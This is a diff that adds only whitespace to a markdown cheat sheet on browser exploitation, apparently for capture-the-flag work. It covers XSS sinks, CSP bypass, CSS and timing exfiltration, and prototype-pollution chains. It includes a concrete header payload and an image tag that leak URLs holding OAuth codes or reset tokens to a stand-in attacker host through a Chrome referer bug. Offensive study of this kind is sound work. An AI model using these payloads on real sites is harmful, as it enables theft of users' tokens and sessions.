@@ -3,6 +3,7 @@
 Use this reference for DOM and browser-side exploitation: XSS, DOM sinks, CSP bypass, client-side path abuse, XS-leaks, cache poisoning, and Node/prototype chains exposed through web apps.
 
 ## Table of Contents
+
 - [Fast triage](#fast-triage)
 - [XSS and DOM sinks](#xss-and-dom-sinks)
 - [Client-side request abuse](#client-side-request-abuse)
@@ -18,6 +19,7 @@ Use this reference for DOM and browser-side exploitation: XSS, DOM sinks, CSP by
 ## Fast triage
 
 Map browser attack surface in this order:
+
 1. sources: URL, hash, query, postMessage, storage, WebSocket, JSON bootstrap, file metadata
 2. sinks: `innerHTML`, jQuery selectors, template renderers, `eval`, framework escape hatches, URL navigators
 3. controls: CSP, Trusted Types, sanitizer, MIME, cache, origin policy, bot/browser context
@@ -28,6 +30,7 @@ Map browser attack surface in this order:
 Start with context, not payload memorization.
 
 High-yield sink families:
+
 - reflected HTML insertion
 - DOM XSS through `location.hash`, `postMessage`, or JSON parsing
 - Shadow DOM and DOM clobbering
@@ -49,6 +52,7 @@ Then move to context-specific bypasses only if needed.
 Treat the browser as an API client you can reprogram.
 
 Patterns:
+
 - client-side path traversal (frontend builds `fetch("/api/" + id)`)
 - parameter pollution where frontend and backend consume different values
 - magic-link plus redirect chains
@@ -56,6 +60,7 @@ Patterns:
 - request smuggling via browser/proxy desync in challenge infra
 
 Always compare:
+
 - what the browser sends,
 - what the backend routes,
 - what the cache keys on.
@@ -63,6 +68,7 @@ Always compare:
 ## CSP and sanitizer bypass
 
 Common routes:
+
 - whitelisted CDN behavior frameworks (`_hyperscript`, Alpine, htmx)
 - missing `base-uri` enabling `<base>` hijack against nonced relative scripts
 - trusted backend routes that bypass frontend sanitization
@@ -71,6 +77,7 @@ Common routes:
 - Unicode normalization mismatches between sanitizer and renderer
 
 Rule:
+
 - if script execution is blocked, switch to allowed script origin, declarative JS, or non-script exfil primitives.
 
 ## Side channels and data exfiltration
@@ -78,6 +85,7 @@ Rule:
 When JS exec is blocked, test read oracles instead.
 
 Patterns:
+
 - CSS-only exfiltration with fonts, width or container queries
 - timing via image loads, cache state, or expensive prefix checks
 - XS-leaks through redirects, load timing, or cross-window behavior
@@ -87,6 +95,7 @@ Patterns:
 ### Leaking a secret in the page URL (no script needed)
 
 When a bot opens a URL containing a secret (OAuth `code`, reset token, query/fragment id) and you only control a sub-resource or sanitized `<img>`:
+
 - Chrome `Link` referer leak (CVE-2025-4664, builds < 136.0.7103.113): the attacker sub-resource responds `Link: <//attacker/leak>; rel="preload"; as="image"; referrerpolicy="unsafe-url"` → Chrome preloads with the **full Referer including query**. Only `<img src=//attacker/x>` is required on the victim page.
 - `baseURI`/`srcdoc` inheritance: a sandboxed `srcdoc` reads the embedder's full URL; older Chrome leaks it cross-origin via session-history confusion (Chromium 41487933). Needs the victim framable.
 - Cookie context decides the delivery: `SameSite=Lax`/unset cookies ride only **top-level** navigations/popups, never cross-site iframes or sub-resources — so make the bot mint the secret via top-level navigation, then read the resulting URL.
@@ -97,6 +106,7 @@ When a bot opens a URL containing a secret (OAuth `code`, reset token, query/fra
 If the target is Node-based, audit merge and nest libraries before chasing classic XSS.
 
 High-yield chains:
+
 - prototype pollution -> app setting override -> auth or feature bypass
 - pollution -> templating gadget -> AST/code execution
 - pollution -> Happy-DOM / VM escape -> server-side JS execution
@@ -110,11 +120,13 @@ Common vectors:
 ```
 
 Rule:
+
 - separate the bug from the gadget. Pollution alone is not impact; identify what consumer reads from the prototype chain.
 
 ## Framework notes
 
 Useful reminders:
+
 - React controlled inputs need native setter + events, not plain `.value = ...`
 - jQuery selector sinks still matter when hashchange or iframe tricks re-enable them
 - Vue / template frameworks often expose constructor or render gadgets once escaping fails
